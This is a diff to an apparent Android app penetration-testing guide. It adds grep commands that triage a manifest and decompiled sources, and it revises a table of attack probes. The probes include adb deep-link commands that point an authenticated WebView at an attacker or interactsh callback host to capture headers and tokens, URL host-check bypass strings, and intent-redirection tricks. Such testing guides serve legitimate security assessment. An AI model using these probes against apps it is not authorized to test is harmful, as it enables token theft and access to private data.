@@ -28,6 +28,16 @@ device the operator provides (Android Studio AVD with a Google APIs image, or
 Genymotion; `adb connect host:5555`). If none is available, say which checks
 need it and do them statically.
 
+Quick static triage of the decoded manifest:
+
+```bash
+M=apktool_out/AndroidManifest.xml
+grep -nE 'android:exported="true"' $M                                   # explicitly exported components
+grep -nE '<data android:(scheme|host|pathPrefix|pathPattern)' $M | sort -u   # deep-link schemes and hosts
+grep -nE 'debuggable|allowBackup|usesCleartextTraffic|networkSecurityConfig' $M
+grep -rnE 'addJavascriptInterface|setAllowUniversalAccessFromFileURLs|loadUrl\(.*getData|getParcelableExtra\(' jadx_out/sources | head -40
+```
+
 ## Static: what to read first
 
 | Where | Look for |
@@ -44,7 +54,7 @@ need it and do them statically.
 
 | Class | Probe (adb from the attacker side, or a PoC app) | Signal |
 |---|---|---|
-| Deep link → authenticated WebView | `adb shell am start -a android.intent.action.VIEW -d "app://open/webview?url=https://attacker.tld"` | WebView loads your page **with** auth headers/cookies or a JS bridge → token theft / bridge calls. Host checks bypass: `https://attacker.tld\@trusted.com`, `https://trusted.com.attacker.tld`, `javascript:`, `intent://`, `file://` |
+| Deep link → authenticated WebView | `adb shell am start -a android.intent.action.VIEW -d "app://open/webview?url=https://dl.<id>.oast.fun/"` (the interactsh hit shows the headers the WebView sent) | WebView loads your page **with** auth headers/cookies or a JS bridge → token theft / bridge calls. Host checks bypass: `https://attacker.tld\@trusted.com`, `https://trusted.com.attacker.tld`, `javascript:`, `intent://`, `file://` |
 | JS bridge abuse | your page in the app's WebView calls `window.Android.<method>()` | sensitive data returned, files read, actions performed |
 | Exported activity bypassing auth | `adb shell am start -n pkg/.SettingsActivity --es email attacker@x` | sensitive screen/action without login or user intent |
 | Intent redirection | send an exported component an `Intent` extra wrapping an intent to a **non-exported** component or `content://` with grant flags | access to private components/files (`FLAG_GRANT_READ_URI_PERMISSION` on the app's FileProvider) |
